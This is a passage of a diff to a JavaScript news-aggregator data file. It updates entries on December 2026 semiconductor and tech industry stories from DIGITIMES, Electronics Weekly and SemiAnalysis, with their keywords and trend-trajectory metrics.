+     "url": "https://www.digitimes.com/news/a20261218VL227/samsung-equipment-sk-hynix-production-2026.html",
+     "time": "12-21 11:25",
+     "ts": 1797823500,
+     "summary": "Samsung Electronics is reportedly evaluating alternatives to mass flow controllers (MFCs) made by Japan's Horiba, while SK Hynix is seeking additional supplies from the company, as component shortages threaten semiconductor equipment delive",
      "source": "DIGITIMES",
      "agenda_layer": "industry",
      "language": "en",
-     "id": "a31e77b45a58",
+     "id": "c16eb72f7462",
      "keywords_zh": [
-      "扩产"
+      "三星电子",
+      "SK海力士",
+      "半导体设备"
      ],
-     "event_type": "扩产",
+     "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:a31e77b45a58",
+     "topic_id": "story:c16eb72f7462",
      "cluster_size": 1,
      "sources": [
       "DIGITIMES"
@@ -3963,8 +3969,8 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "DIGITIMES",
-       "title": "LG Innotek commits KRW2.27 trillion to FC-BGA capacity in South Korea and Vietnam",
-       "url": "https://www.digitimes.com/news/a20261219PR200/lg-innotek-fc-bga-investment-production-vietnam-subsidiary.html"
+       "title": "Samsung, SK Hynix face shortage of Japanese chip equipment parts",
+       "url": "https://www.digitimes.com/news/a20261218VL227/samsung-equipment-sk-hynix-production-2026.html"
       }
      ],
      "trajectory": {
@@ -3973,7 +3979,7 @@ window.DATA = {
        2
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
@@ -3988,22 +3994,22 @@ window.DATA = {
      }
     },
     {
-     "title": "South Korea urged to tighten EV battery data standards",
-     "url": "https://www.digitimes.com/news/a20261218PD215/data-competition-ev-battery-market-automakers.html",
-     "time": "12-21 09:51",
-     "ts": 1797817877,
-     "summary": "As competition in the electric vehicle (EV) market intensifies, battery safety throughout a vehicle's operating life is drawing greater attention. South Korea should improve the reliability of battery data throughout the battery life cycle ",
+     "title": "India says two chip materials makers have committed to local manufacturing",
+     "url": "https://www.digitimes.com/news/a20261221VL205/materials-manufacturing-government-plant-semicon.html",
+     "time": "12-21 11:10",
+     "ts": 1797822600,
+     "summary": "Two major semiconductor materials manufacturers have committed to producing in India following talks held during his recent visit to Japan, India's Union Minister for Electronics and Information Technology Ashwini Vaishnaw said on December ",
      "source": "DIGITIMES",
      "agenda_layer": "industry",
      "language": "en",
-     "id": "ee52a8c339a0",
+     "id": "d5d8d2a46ec3",
      "keywords_zh": [
-      "新能源汽车"
+      "半导体 / 芯片"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:ee52a8c339a0",
+     "topic_id": "story:d5d8d2a46ec3",
      "cluster_size": 1,
      "sources": [
       "DIGITIMES"
@@ -4017,8 +4023,8 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "DIGITIMES",
-       "title": "South Korea urged to tighten EV battery data standards",
-       "url": "https://www.digitimes.com/news/a20261218PD215/data-competition-ev-battery-market-automakers.html"
+       "title": "India says two chip materials makers have committed to local manufacturing",
+       "url": "https://www.digitimes.com/news/a20261221VL205/materials-manufacturing-government-plant-semicon.html"
       }
      ],
      "trajectory": {
@@ -4027,7 +4033,7 @@ window.DATA = {
        3
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
@@ -4042,22 +4048,26 @@ window.DATA = {
      }
     },
     {
-     "title": "Anthropic to block LLM pretraining research on next Claude Opus, drawing charges of anti-competitive behavior",
-     "url": "https://www.digitimes.com/news/a20261221VL201/anthropic-claude-opus-llm-flagship.html",
-     "time": "12-21 09:45",
-     "ts": 1797817500,
-     "summary": "Anthropic will stop its next flagship model from helping anyone research how large language models are built, a decision that has turned a safety policy into a fight over who gets to advance frontier AI. The company says the move will slow ",
+     "title": "Samsung set to retake DRAM lead as China's CXMT gains ground",
+     "url": "https://www.digitimes.com/news/a20261221VL210/samsung-dram-cxmt-revenue-sk-hynix.html",
+     "time": "12-21 10:54",
+     "ts": 1797821640,
+     "summary": "Samsung Electronics is set to reclaim its position as the world's largest DRAM supplier by annual revenue in 2026, a year after losing the lead to SK Hynix, while China's ChangXin Memory Technologies (CXMT) is expected to increase its marke",
      "source": "DIGITIMES",
      "agenda_layer": "industry",
      "language": "en",
-     "id": "b2024963baaa",
+     "id": "fecf23ecb60b",
      "keywords_zh": [
-      "半导体 / 芯片"
+      "三星电子",
+      "SK海力士",
+      "长鑫科技"
      ],
      "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:b2024963baaa",
+     "related_assets": [
+      "兆易创新"
+     ],
+     "relevance_score": 9,
+     "topic_id": "story:fecf23ecb60b",
      "cluster_size": 1,
      "sources": [
       "DIGITIMES"
@@ -4071,8 +4081,8 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "DIGITIMES",
-       "title": "Anthropic to block LLM pretraining research on next Claude Opus, drawing charges of anti-competitive behavior",
-       "url": "https://www.digitimes.com/news/a20261221VL201/anthropic-claude-opus-llm-flagship.html"
+       "title": "Samsung set to retake DRAM lead as China's CXMT gains ground",
+       "url": "https://www.digitimes.com/news/a20261221VL210/samsung-dram-cxmt-revenue-sk-hynix.html"
       }
      ],
      "trajectory": {
@@ -4081,7 +4091,7 @@ window.DATA = {
        4
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
@@ -4096,22 +4106,22 @@ window.DATA = {
      }
     },
     {
-     "title": "OpenAI faces tougher credit terms as it leans on Skydive and hardware for its IPO story",
-     "url": "https://www.digitimes.com/news/a20261221VL208/openai-ipo-hardware-2027-apple.html",
-     "time": "12-21 09:41",
-     "ts": 1797817315,
-     "summary": "In December, OpenAI unveiled an agent that can drive a Mac in real time and confirmed that its first gadget is coming in 2027. Behind both announcements lies a tougher problem: investors are getting nervous.",
+     "title": "Athemaster expects 2026 revenue to grow up to 90% as AI drives data platform demand",
+     "url": "https://www.digitimes.com/news/a20261221PD203/data-revenue-development-governance-demand.html",
+     "time": "12-21 10:43",
+     "ts": 1797820980,
+     "summary": "Taiwanese data and AI services provider Athemaster expects its 2026 revenue to grow by up to 90% from a year earlier, with overall gross margin above 40%, as customers in finance, semiconductors, telecommunications, and manufacturing have l",
      "source": "DIGITIMES",
      "agenda_layer": "industry",
      "language": "en",
-     "id": "f7bfeb1a018b",
+     "id": "90335d650946",
      "keywords_zh": [
-      "半导体 / 芯片"
+      "人工智能"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:f7bfeb1a018b",
+     "topic_id": "story:90335d650946",
      "cluster_size": 1,
      "sources": [
       "DIGITIMES"
@@ -4125,8 +4135,8 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "DIGITIMES",
-       "title": "OpenAI faces tougher credit terms as it leans on Skydive and hardware for its IPO story",
-       "url": "https://www.digitimes.com/news/a20261221VL208/openai-ipo-hardware-2027-apple.html"
+       "title": "Athemaster expects 2026 revenue to grow up to 90% as AI drives data platform demand",
+       "url": "https://www.digitimes.com/news/a20261221PD203/data-revenue-development-governance-demand.html"
       }
      ],
      "trajectory": {
@@ -4135,7 +4145,7 @@ window.DATA = {
        5
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
@@ -4150,23 +4160,22 @@ window.DATA = {
      }
     },
     {
-     "title": "Samsung SDI targets humanoid robots with higher-power batteries",
-     "url": "https://www.digitimes.com/news/a20261217VL219/samsung-sdi-2027-samsung-manufacturing-capacity.html",
-     "time": "12-21 09:41",
-     "ts": 1797817282,
-     "summary": "Samsung SDI reportedly plans to supply higher-power cylindrical batteries for Samsung Electronics' humanoid robots in the second half of 2027, as the South Korean battery maker expands beyond electric vehicles (EVs) and prepares to commerci",
+     "title": "Sigurd sets 2027 capex at nearly NT$7 billion",
+     "url": "https://www.digitimes.com/news/a20261220PD201/sigurd-2027-capex-ic-testing-equipment.html",
+     "time": "12-21 10:35",
+     "ts": 1797820500,
+     "summary": "Taiwanese IC testing and packaging company Sigurd Microelectronics has approved a capital expenditure (capex) budget of NT$6.92 billion (approx. US$209.25 million) for 2027, down more than 20% from the roughly NT$8.8 billion actually spent ",
      "source": "DIGITIMES",
      "agenda_layer": "industry",
      "language": "en",
-     "id": "1f789646e195",
+     "id": "68e14e44abd2",
      "keywords_zh": [
-      "三星电子",
-      "新能源汽车"
+      "AI资本开支"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:1f789646e195",
+     "topic_id": "story:68e14e44abd2",
      "cluster_size": 1,
      "sources": [
       "DIGITIMES"
@@ -4180,8 +4189,8 @@ window.DATA = {
      "cluster_urls": [
       {
        "source": "DIGITIMES",
-       "title": "Samsung SDI targets humanoid robots with higher-power batteries",
-       "url": "https://www.digitimes.com/news/a20261217VL219/samsung-sdi-2027-samsung-manufacturing-capacity.html"
+       "title": "Sigurd sets 2027 capex at nearly NT$7 billion",
+       "url": "https://www.digitimes.com/news/a20261220PD201/sigurd-2027-capex-ic-testing-equipment.html"
       }
      ],
      "trajectory": {
@@ -4190,7 +4199,61 @@ window.DATA = {
        6
       ],
       "observations": 1,
-      "first_seen": 1797820161
+      "first_seen": 1797832173
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "industry"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Ed Sees Opportunity In The Threat-Fest",
+     "url": "https://www.electronicsweekly.com/blogs/mannerisms/ed-the-serial-ceo/ed-spots-an-opportunity-in-the-threat-fest-2026-12",
+     "time": "12-21 09:10",
+     "ts": 1797815408,
+     "summary": "Another day another warning of horrors to come &#8211; it seems like everyone is queueing up to give vague warnings of undefined catastrophic events, Ed confides to his diary. I [&#8230;] The post Ed Sees Opportunity In The Threat-Fest appe",
+     "source": "Electronics Weekly",
+     "agenda_layer": "industry",
+     "language": "en",
+     "id": "bde4d667a689",
+     "keywords_zh": [
+      "半导体 / 芯片"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:bde4d667a689",
+     "cluster_size": 1,
+     "sources": [
+      "Electronics Weekly"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "industry"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Electronics Weekly",
+       "title": "Ed Sees Opportunity In The Threat-Fest",
+       "url": "https://www.electronicsweekly.com/blogs/mannerisms/ed-the-serial-ceo/ed-spots-an-opportunity-in-the-threat-fest-2026-12"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       7
+      ],
+      "observations": 1,
+      "first_seen": 1797832173
      },
      "resonance": {
       "confirmed": false,
@@ -4239,18 +4302,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "rebound",
+      "label": "steady",
       "points": [
-       6,
        15,
        16,
        20,
        20,
        22,
        25,
-       7
+       7,
+       8
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797353838
      },
      "resonance": {
@@ -4300,11 +4363,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       8
+       8,
+       9
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -4354,11 +4418,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       9
+       9,
+       10
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -4408,11 +4473,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       10
+       10,
+       11
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797820161
      },
      "resonance": {
@@ -4425,6 +4491,61 @@ window.DATA = {
        "media"
       ],
       "time_windows": 1
+     }
+    },
+    {
+     "title": "China’s West Texas: Inside Inner Mongolia’s 34GW Datacenter Market",
+     "url": "https://newsletter.semianalysis.com/p/chinas-west-texas-inside-inner-mongolias",
+     "time": "12-20 13:34",
+     "ts": 1797744875,
+     "summary": "Busy racks, full substations, the world&#8217;s tallest cooling tower and a large pipeline waiting on chips, power, and land",
+     "source": "SemiAnalysis",
+     "agenda_layer": "industry",
+     "language": "en",
+     "id": "793d4bb40906",
+     "keywords_zh": [
+      "数据中心"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:793d4bb40906",
+     "cluster_size": 1,
+     "sources": [
+      "SemiAnalysis"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "industry"
+     ],
+     "cluster_urls": [
+      {
+       "source": "SemiAnalysis",
+       "title": "China’s West Texas: Inside Inner Mongolia’s 34GW Datacenter Market",
+       "url": "https://newsletter.semianalysis.com/p/chinas-west-texas-inside-inner-mongolias"
+      }
+     ],
+     "trajectory": {
+      "label": "decay",
+      "points": [
+       2,
+       12
+      ],
+      "observations": 2,
+      "first_seen": 1797773346
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "industry"
+      ],
+      "time_windows": 2
      }
     },
     {
@@ -4462,18 +4583,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        7,
        7,
        7,
        7,
        7,
-       7,
        8,
-       11
+       11,
+       13
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4525,18 +4646,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        8,
        8,
        8,
        8,
        8,
-       8,
        9,
-       12
+       12,
+       14
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4586,18 +4707,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        9,
        9,
        9,
        9,
        9,
-       9,
        10,
-       13
+       13,
+       15
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4647,18 +4768,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        10,
        10,
        10,
        10,
        10,
-       10,
        11,
-       14
+       14,
+       16
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4708,18 +4829,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        11,
        11,
        11,
        11,
        11,
-       11,
        12,
-       15
+       15,
+       17
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4769,18 +4890,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        12,
        12,
        12,
        12,
        12,
-       12,
        13,
-       16
+       16,
+       18
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4830,18 +4951,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        13,
        13,
        13,
        13,
        13,
-       13,
        14,
-       17
+       17,
+       19
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4891,18 +5012,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        14,
        14,
        14,
        14,
        14,
-       14,
        15,
-       18
+       18,
+       20
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -4952,18 +5073,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        15,
        15,
        15,
        15,
        15,
-       15,
        16,
-       19
+       19,
+       21
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -5015,18 +5136,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        16,
        16,
        16,
        16,
        16,
-       16,
        17,
-       20
+       20,
+       22
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -5076,18 +5197,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        17,
        17,
        17,
        17,
        17,
-       17,
        18,
-       21
+       21,
+       23
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -5137,18 +5258,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        18,
        18,
        18,
        18,
        18,
-       18,
        19,
-       22
+       22,
+       24
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -5161,6 +5282,67 @@ window.DATA = {
        "media"
       ],
       "time_windows": 7
+     }
+    },
+    {
+     "title": "Worries About UMTS",
+     "url": "https://www.electronicsweekly.com/blogs/mannerisms/yarns/worries-about-umts-2026-12",
+     "time": "12-18 22:22",
+     "ts": 1797603744,
+     "summary": "30 years ago senior mobile phone executives were worrying about the problems ahead in creating a global standard out of the third generation digital mobile phone proposal UMTS. “To have [&#8230;] The post Worries About UMTS appeared first o",
+     "source": "Electronics Weekly",
+     "agenda_layer": "industry",
+     "language": "en",
+     "id": "c337865bf222",
+     "keywords_zh": [
+      "半导体 / 芯片"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:c337865bf222",
+     "cluster_size": 1,
+     "sources": [
+      "Electronics Weekly"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "industry"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Electronics Weekly",
+       "title": "Worries About UMTS",
+       "url": "https://www.electronicsweekly.com/blogs/mannerisms/yarns/worries-about-umts-2026-12"
+      }
+     ],
+     "trajectory": {
+      "label": "decay",
+      "points": [
+       19,
+       19,
+       19,
+       19,
+       19,
+       19,
+       20,
+       25
+      ],
+      "observations": 8,
+      "first_seen": 1797647378
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "industry"
+      ],
+      "time_windows": 6
      }
     },
     {
@@ -5198,18 +5380,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "decay",
       "points": [
-       21,
        21,
        20,
        21,
        21,
        21,
        22,
-       23
+       23,
+       26
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -5261,18 +5443,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "decay",
       "points": [
-       22,
        22,
        21,
        22,
        22,
        22,
        23,
-       24
+       24,
+       27
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -5322,18 +5504,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "decay",
       "points": [
-       23,
        23,
        22,
        23,
        23,
        23,
        24,
-       25
+       25,
+       28
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -5383,18 +5565,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "decay",
       "points": [
-       24,
        24,
        23,
        24,
        24,
        24,
        25,
-       26
+       26,
+       29
       ],
-      "observations": 11,
+      "observations": 12,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -5407,6 +5589,252 @@ window.DATA = {
        "media"
       ],
       "time_windows": 9
+     }
+    },
+    {
+     "title": "DRAM spot price continues to fall",
+     "url": "https://www.electronicsweekly.com/news/business/dram-spot-price-falling-2026-12",
+     "time": "12-18 14:15",
+     "ts": 1797574555,
+     "summary": "Overall demand has shown no improvement, leaving the market without buying support, said TrendForce yesterday. ‘Most suppliers have stopped quoting proactively to wait and see how conditions develop, resulting in [&#8230;] The post DRAM spo",
+     "source": "Electronics Weekly",
+     "agenda_layer": "industry",
+     "language": "en",
+     "id": "9601fb939386",
+     "keywords_zh": [
+      "DRAM"
+     ],
+     "event_type": "",
+     "related_assets": [
+      "兆易创新"
+     ],
+     "relevance_score": 5,
+     "topic_id": "story:9601fb939386",
+     "cluster_size": 1,
+     "sources": [
+      "Electronics Weekly"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "industry"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Electronics Weekly",
+       "title": "DRAM spot price continues to fall",
+       "url": "https://www.electronicsweekly.com/news/business/dram-spot-price-falling-2026-12"
+      }
+     ],
+     "trajectory": {
+      "label": "decay",
+      "points": [
+       25,
+       25,
+       25,
+       25,
+       25,
+       25,
+       26,
+       30
+      ],
+      "observations": 10,
+      "first_seen": 1797588349
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "industry"
+      ],
+      "time_windows": 8
+     }
+    },
+    {
+     "title": "Datacentre building boom to last through 2027",
+     "url": "https://www.electronicsweekly.com/news/business/data-centre-building-boom-to-last-through-2027-2026-12",
+     "time": "12-18 14:12",
+     "ts": 1797574329,
+     "summary": "Q3 Datacentre Physical Infrastructure (DCPI) manufacturer revenues grew 39% YoY to $17.5 billion, says Dell’Oro, as demand for AI datacentre capacity shows no sign of softening. “Financial markets may be [&#8230;] The post Datacentre buildi",
+     "source": "Electronics Weekly",
+     "agenda_layer": "industry",
+     "language": "en",
+     "id": "e962a95de0af",
+     "keywords_zh": [
+      "人工智能"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:e962a95de0af",
+     "cluster_size": 1,
+     "sources": [
+      "Electronics Weekly"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "industry"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Electronics Weekly",
+       "title": "Datacentre building boom to last through 2027",
+       "url": "https://www.electronicsweekly.com/news/business/data-centre-building-boom-to-last-through-2027-2026-12"
+      }
+     ],
+     "trajectory": {
+      "label": "decay",
+      "points": [
+       26,
+       26,
+       26,
+       26,
+       26,
+       26,
+       27,
+       31
+      ],
+      "observations": 10,
+      "first_seen": 1797588349
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "industry"
+      ],
+      "time_windows": 8
+     }
+    },
+    {
+     "title": "Navitas and  X-Fab to invest $100m in SiC by 2030",
+     "url": "https://www.electronicsweekly.com/news/business/navigate-and-x-fab-to-invest-100m-in-sic-by-2030-2026-12",
+     "time": "12-18 14:05",
+     "ts": 1797573946,
+     "summary": "Navitas Semiconductor, the power semiconductor specialist, and X‑FAB, the foundry company, are to invest $100 million by 2030 in SiC technology development and manufacturing capacity at X-Fab’s Lubbock Texas fab (pictured). [&#8230;] The po",
+     "source": "Electronics Weekly",
+     "agenda_layer": "industry",
+     "language": "en",
+     "id": "191b599cc512",
+     "keywords_zh": [
+      "晶圆代工"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:191b599cc512",
+     "cluster_size": 1,
+     "sources": [
+      "Electronics Weekly"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "industry"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Electronics Weekly",
+       "title": "Navitas and  X-Fab to invest $100m in SiC by 2030",
+       "url": "https://www.electronicsweekly.com/news/business/navigate-and-x-fab-to-invest-100m-in-sic-by-2030-2026-12"
+      }
+     ],
+     "trajectory": {
+      "label": "decay",
+      "points": [
+       27,
+       27,
+       27,
+       27,
+       27,
+       27,
+       28,
+       32
+      ],
+      "observations": 10,
+      "first_seen": 1797588349
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "industry"
+      ],
+      "time_windows": 8
+     }
+    },
+    {
+     "title": "Eicedriver 650V half-bridge gate driver ICs",
+     "url": "https://www.electronicsweekly.com/news/products/eicedriver-650v-half-bridge-gate-driver-ics-2026-12",
+     "time": "12-18 14:03",
+     "ts": 1797573802,
+     "summary": "Infineon has introduced two EiceDRIVER 650V half-bridge gate driver ICs for IGBTs, silicon MOSFETs and CoolSiC MOSFETs. The devices are the industry&#8217;s first 650V half-bridge gate driver ICs to integrate [&#8230;] The post Eicedriver 6",
+     "source": "Electronics Weekly",
+     "agenda_layer": "industry",
+     "language": "en",
+     "id": "f8886e8b1492",
+     "keywords_zh": [
+      "半导体 / 芯片"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:f8886e8b1492",
+     "cluster_size": 1,
+     "sources": [
+      "Electronics Weekly"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "industry"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Electronics Weekly",
+       "title": "Eicedriver 650V half-bridge gate driver ICs",
+       "url": "https://www.electronicsweekly.com/news/products/eicedriver-650v-half-bridge-gate-driver-ics-2026-12"
+      }
+     ],
+     "trajectory": {
+      "label": "decay",
+      "points": [
+       28,
+       28,
+       28,
+       28,
+       28,
+       28,
+       29,
+       33
+      ],
+      "observations": 10,
+      "first_seen": 1797588349
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "industry"
+      ],
+      "time_windows": 8
      }
     },
     {
@@ -5444,18 +5872,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
-       30,
        30,
        24,
        30,
        30,
        30,
        31,
-       27
+       27,
+       34
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -5505,18 +5933,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
-       31,
        31,
        25,
        31,
        31,
        31,
        32,
-       28
+       28,
+       35
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -5566,18 +5994,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
-       32,
        32,
        26,
        32,
        32,
        32,
        33,
-       29
+       29,
+       36
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -5629,18 +6057,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
-       36,
        36,
        30,
        36,
        36,
        36,
        37,
-       30
+       30,
+       37
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -5653,6 +6081,64 @@ window.DATA = {
        "industry"
       ],
       "time_windows": 10
+     }
+    },
+    {
+     "title": "Ingot We Trust: Musk’s Moves Towards U.S. Solar Supremacy",
+     "url": "https://newsletter.semianalysis.com/p/ingot-we-trust-musks-moves-towards",
+     "time": "12-17 23:05",
+     "ts": 1797519916,
+     "summary": "How ChipBook data led us to Tesla's Fort Bend and SpaceX's Bastrop solar fabs, why the tools arrived years early, the HJT and TOPCon split, and what 2,102 crystal pullers mean in gigawatts and land",
+     "source": "SemiAnalysis",
+     "agenda_layer": "industry",
+     "language": "en",
+     "id": "5d7077e899b2",
+     "keywords_zh": [
+      "半导体 / 芯片"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:5d7077e899b2",
+     "cluster_size": 1,
+     "sources": [
+      "SemiAnalysis"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "industry"
+     ],
+     "cluster_urls": [
+      {
+       "source": "SemiAnalysis",
+       "title": "Ingot We Trust: Musk’s Moves Towards U.S. Solar Supremacy",
+       "url": "https://newsletter.semianalysis.com/p/ingot-we-trust-musks-moves-towards"
+      }
+     ],
+     "trajectory": {
+      "label": "steady",
+      "points": [
+       16,
+       23,
+       37,
+       38,
+       38
+      ],
+      "observations": 5,
+      "first_seen": 1797561452
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "industry"
+      ],
+      "time_windows": 5
      }
     },
     {
@@ -5690,18 +6176,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
-       37,
        37,
        31,
        37,
        38,
        37,
        39,
-       31
+       31,
+       39
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -5752,18 +6238,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
-       38,
        38,
        32,
        38,
        39,
        38,
        40,
-       32
+       32,
+       40
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -5815,18 +6301,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "surge",
+      "label": "decay",
       "points": [
-       39,
        39,
        33,
        39,
        40,
        39,
        41,
-       33
+       33,
+       41
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -5876,18 +6362,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
